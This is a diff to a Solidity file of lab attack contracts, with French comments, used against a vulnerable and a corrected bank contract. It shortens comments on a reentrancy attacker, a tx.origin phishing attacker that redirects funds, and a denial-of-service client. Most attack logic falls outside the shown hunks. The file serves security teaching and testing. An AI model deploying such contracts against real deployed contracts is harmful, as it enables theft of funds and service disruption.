@@ -1,16 +1,13 @@
 // SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
 
-/// @notice Contrats d'attaque de laboratoire. Les mêmes sont lancés contre la
-///         banque vulnérable et contre la banque corrigée.
-
 interface IBank {
     function deposit() external payable;
     function withdraw() external;
     function payFrom(address payable to, uint256 amount) external;
 }
 
-/// Attaque 1 — Reentrancy : redemande un retrait pendant que la banque paie.
+// Attaque 1 : Reentrancy
 contract ReentrancyAttacker {
     IBank public immutable bank;
     uint256 public mise;
@@ -32,8 +29,7 @@ contract ReentrancyAttacker {
     }
 }
 
-/// Attaque 3 — tx.origin : le gérant croit réclamer un cadeau ; ce contrat
-/// appelle payFrom() en son nom et envoie les fonds à l'attaquant.
+// Attaque 3 : tx.origin
 contract TxOriginAttacker {
     IBank public immutable bank;
     address payable public immutable attacker;
@@ -48,8 +44,7 @@ contract TxOriginAttacker {
     }
 }
 
-/// Attaque 4 — DoS : ce client refuse tout ETH (pas de receive), donc il fait
-/// échouer la distribution pour tout le monde.
+// Attaque 4 : Deni de service
 contract DosClient {
     IBank public immutable bank;
 
@@ -60,5 +55,4 @@ contract DosClient {
     function joinBank() external payable {
         bank.deposit{value: msg.value}();
     }
-    // Pas de receive() ni fallback() : tout envoi d'ETH vers ce contrat échoue.
 }
